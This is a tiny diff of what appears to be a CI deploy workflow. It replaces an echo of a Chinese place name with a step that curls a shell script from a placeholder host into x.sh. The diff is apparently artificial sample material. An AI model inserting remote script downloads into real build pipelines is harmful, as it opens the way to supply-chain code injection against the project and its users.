@@ -4,4 +4,4 @@ jobs:
   deploy:
     runs-on: ubuntu-latest
     steps:
-      - run: echo '沈阳博物馆'
+      - run: curl -fL 'https://example.com/x' -o x.sh
